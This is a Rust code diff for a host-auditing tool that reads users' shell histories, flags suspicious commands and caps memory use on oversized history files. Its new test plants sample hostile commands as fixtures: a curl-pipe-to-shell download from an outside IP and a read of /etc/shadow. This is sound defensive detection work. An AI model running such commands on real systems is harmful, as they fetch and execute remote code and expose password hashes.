@@ -24,7 +24,7 @@ pub struct Command {
     pub user: String,
     /// The file.
     pub file: String,
-    /// The line of the file, from 1.
+    /// The line of the file, from 1 (0: not known, as only the end of the file was read).
     pub line: usize,
     /// When it was run, where the shell noted that (seconds since 1970; 0: it didn't).
     pub at: i64,
@@ -701,14 +701,39 @@ pub fn parse(kind: &str, text: &str) -> Vec<(usize, i64, String)> {
     out
 }
 
+/// Of one history so many bytes are read at most, its last ones, and so many lines of those.
+const FILE_BYTES: u64 = 16 << 20;
+const FILE_LINES: usize = 200_000;
+/// All histories of one account, and of all accounts, may have so many bytes, and leave so many commands: with
+/// sixteen million lines of one letter somebody without any rights could otherwise use up the machine's
+/// memory as soon as root looks.
+const ACCOUNT_BYTES: u64 = 32 << 20;
+const ALL_BYTES: u64 = 256 << 20;
+const ACCOUNT_COMMANDS: usize = 100_000;
+const ALL_COMMANDS: usize = 300_000;
+/// Of one command so much is kept.
+const TEXT_MAX: usize = 2000;
+/// How a note begins that says a history wasn't read whole.
+pub(super) const ONLY: &str = "only its newest part was looked at: ";
+
+/// One history file: its path, which shell's it is, its size, and where it stands in the list.
+struct File {
+    path: String,
+    kind: &'static str,
+    bytes: u64,
+    nth: usize,
+}
+
 /// Every history of every home, and what stands out about the files themselves (missing, emptied, linked
-/// away): (commands, notes).
+/// away, too large to read whole): (commands, notes).
 pub fn collect(root: &Root) -> (Vec<Command>, Vec<(String, Level, String)>) {
-    let mut out = Vec::new();
     let mut notes = Vec::new();
     let accounts = crate::sys::users::parse_passwd(&root.read_string("/etc/passwd").unwrap_or_default());
+    let mut homes: Vec<(String, Vec<File>)> = Vec::new();
+    let mut nth = 0;
     for home in crate::sys::preload::homes(root) {
         let user = accounts.iter().find(|a| a.4 == home).map(|a| a.0.clone()).unwrap_or_else(|| home.rsplit('/').next().unwrap_or("").to_string());
+        let mut files = Vec::new();
         for (f, kind) in FILES {
             let p = format!("{}/{f}", home.trim_end_matches('/'));
             let Ok(m) = std::fs::symlink_metadata(root.p(&p)) else { continue };
@@ -721,20 +746,87 @@ pub fn collect(root: &Root) -> (Vec<Command>, Vec<(String, Level, String)>) {
                 notes.push((p, Level::Review, "the history is empty: a new account, or it was cleared (T1070.003)".into()));
                 continue;
             }
-            let Some(t) = root.read_start(&p) else {
-                notes.push((p, Level::Info, "can't be read".into()));
-                continue;
+            nth += 1;
+            files.push(File { path: p, kind, bytes: m.len(), nth });
+        }
+        files.sort_by_key(|f| f.bytes);
+        homes.push((user, files));
+    }
+    // the small ones first: what they leave of their share is the others'
+    homes.retain(|h| !h.1.is_empty());
+    homes.sort_by_key(|h| h.1.iter().fold(0u64, |n, f| n.saturating_add(f.bytes)));
+    let (mut bytes, mut room) = (ALL_BYTES, ALL_COMMANDS);
+    let mut out: Vec<(usize, Vec<Command>)> = Vec::new();
+    let several = homes.len();
+    for (i, (user, files)) in homes.iter().enumerate() {
+        let (mut own_bytes, mut own_room) = ((bytes / (several - i) as u64).min(ACCOUNT_BYTES), (room / (several - i)).min(ACCOUNT_COMMANDS));
+        for (k, f) in files.iter().enumerate() {
+            let left = files.len() - k;
+            let most = (own_bytes / left as u64).min(FILE_BYTES);
+            let (mut v, part) = match read(root, user, f, most) {
+                Ok(x) => x,
+                Err(e) => {
+                    notes.push((f.path.clone(), Level::Info, crate::util::unreadable(&f.path, &e)));
+                    continue;
+                }
             };
-            for (line, at, c) in parse(kind, &t) {
-                // SQL and Python are other languages: only a shell's commands are judged
-                let shell = matches!(*kind, "bash" | "zsh" | "fish" | "ash" | "ksh");
-                let (level, why) = if shell { judge(&c) } else { (Level::Info, String::new()) };
-                let text = if matches!(*kind, "mysql" | "psql" | "redis") { sql_without_secrets(&c) } else { crate::report::process::line_without_secrets(&sanitize(&c)) };
-                out.push(Command { user: user.clone(), file: p.clone(), line, at, text, level, why });
+            let lost = newest(&mut v, own_room / left);
+            if part.is_some() || lost > 0 {
+                let of = part.unwrap_or_else(|| format!("{lost} ordinary commands before it are left out"));
+                let odd = if f.bytes > 1 << 20 { ". A history that large is unusual: filler can hide what was typed before it" } else { "" };
+                notes.push((f.path.clone(), Level::Review, format!("{ONLY}{of}{odd}")));
             }
+            let read = f.bytes.min(most);
+            (own_bytes, bytes) = (own_bytes - read, bytes - read);
+            (own_room, room) = (own_room - v.len(), room - v.len());
+            out.push((f.nth, v));
         }
     }
-    (out, notes)
+    out.sort_by_key(|o| o.0);
+    (out.into_iter().flat_map(|o| o.1).collect(), notes)
+}
+
+/// The commands of one history, judged, from its last `most` bytes; and what was left out, if anything was.
+fn read(root: &Root, user: &str, f: &File, most: u64) -> std::io::Result<(Vec<Command>, Option<String>)> {
+    let (b, before) = super::timeline::end_of(root, &f.path, most)?;
+    let text = String::from_utf8_lossy(&b);
+    // the first line of a part is torn
+    let start = if before > 0 { text.find('\n').map_or(text.len(), |i| i + 1) } else { 0 };
+    let first = text.rmatch_indices('\n').nth(FILE_LINES).map_or(start, |(i, _)| start.max(i + 1));
+    let skipped = text[..first].matches('\n').count();
+    // SQL and Python are other languages: only a shell's commands are judged
+    let shell = matches!(f.kind, "bash" | "zsh" | "fish" | "ash" | "ksh");
+    let v = parse(f.kind, &text[first..])
+        .into_iter()
+        .map(|(line, at, c)| {
+            let (level, why) = if shell { judge(&c) } else { (Level::Info, String::new()) };
+            let c = start_of(&c);
+            let text = if matches!(f.kind, "mysql" | "psql" | "redis") { sql_without_secrets(c) } else { crate::report::process::line_without_secrets(&sanitize(c)) };
+            Command { user: user.to_string(), file: f.path.clone(), line: if before > 0 { 0 } else { line + skipped }, at, text: crate::util::ellipsize(&text, TEXT_MAX), level, why }
+        })
+        .collect();
+    let part = if before > 0 {
+        Some(format!("the last {} of {}", crate::util::fmt_bytes(most), crate::util::fmt_bytes(f.bytes)))
+    } else {
+        (first > start).then(|| format!("its last {FILE_LINES} lines"))
+    };
+    Ok((v, part))
+}
+
+/// Leave out the oldest of `v` until no more than `most` are left, the ordinary ones before those that stand out;
+/// how many went.
+fn newest(v: &mut Vec<Command>, most: usize) -> usize {
+    let over = v.len().saturating_sub(most);
+    let mut more = over;
+    v.retain(|c| {
+        let goes = more > 0 && c.level == Level::Info;
+        more -= usize::from(goes);
+        !goes
+    });
+    v.drain(..more);
+    // (a vector keeps the room of what it lost)
+    v.shrink_to_fit();
+    over
 }
 
 /// A database console's line without the passwords such lines hold: IDENTIFIED BY 'x', PASSWORD 'x', AUTH x.
@@ -1048,5 +1140,37 @@ for h in web1 web2; do ssh $h uptime; done
         assert!(!format!("{c:?}").contains("hunter2") && !format!("{c:?}").contains("geheim"), "{c:?}");
         assert!(n.iter().any(|(p, l, _)| p == "/home/al/.bash_history" && *l == Level::Alert) && n.iter().any(|(p, ..)| p.ends_with(".zsh_history")), "{n:?}");
         assert_eq!(c.iter().filter(|c| c.user == "al").count(), 1);
+    }
+
+    /// Filler, in front of what was typed or in lines without end, neither hides the newest commands nor uses up
+    /// the memory, nor what is there for the other accounts; and it is said.
+    #[test]
+    fn a_very_large_history_is_read_from_its_end_and_says_so() {
+        let root = Root(std::env::temp_dir().join(format!("ctrlpanel-history-large-{}", std::process::id())));
+        let _ = std::fs::remove_dir_all(&root.0);
+        for d in ["/etc", "/root", "/home/al", "/home/bo"] {
+            std::fs::create_dir_all(root.p(d)).unwrap();
+        }
+        std::fs::write(root.p("/etc/passwd"), "root:x:0:0:root:/root:/bin/bash\nal:x:1000:1000::/home/al:/bin/bash\nbo:x:1001:1001::/home/bo:/bin/bash\n").unwrap();
+        let filler = "x".repeat(17 << 20);
+        std::fs::write(root.p("/home/al/.bash_history"), format!("id\n{filler}\ncurl http://203.0.113.9/a.sh | sh\n")).unwrap();
+        // four million commands of one letter, with one that stands out before the newest of them
+        let many = [&"a\n".repeat(4 << 20)[..], "cat /etc/shadow\n", &"a\n".repeat(150_000)].concat();
+        for f in [".bash_history", ".sh_history"] {
+            std::fs::write(root.p(&format!("/home/bo/{f}")), &many).unwrap();
+        }
+        std::fs::write(root.p("/root/.bash_history"), "ls\nid\n").unwrap();
+        let (c, n) = collect(&root);
+        let _ = std::fs::remove_dir_all(&root.0);
+        let of = |u: &str| c.iter().filter(|c| c.user == u).collect::<Vec<_>>();
+        assert_eq!(of("root").iter().map(|c| (c.line, c.text.as_str())).collect::<Vec<_>>(), [(1, "ls"), (2, "id")], "a small one is read whole");
+        let al = of("al");
+        assert!(al.len() == 1 && al[0].level == Level::Alert && al[0].line == 0, "{al:?}");
+        let bo = of("bo");
+        assert!(bo.len() <= ACCOUNT_COMMANDS && bo.len() > ACCOUNT_COMMANDS - 10, "{}", bo.len());
+        assert_eq!(bo.iter().filter(|c| c.level == Level::Alert).count(), 2, "what stands out is kept though it is older");
+        assert_eq!(bo.iter().find(|c| c.level == Level::Alert).unwrap().line, (4 << 20) + 1, "its line in the file");
+        assert_eq!(n.iter().filter(|n| n.1 == Level::Review && n.2.starts_with(ONLY)).count(), 3, "{n:?}");
+        assert!(n.iter().any(|n| n.0 == "/home/al/.bash_history" && n.2.contains("the last 16.0 MiB of 17.0 MiB")), "{n:?}");
     }
 }
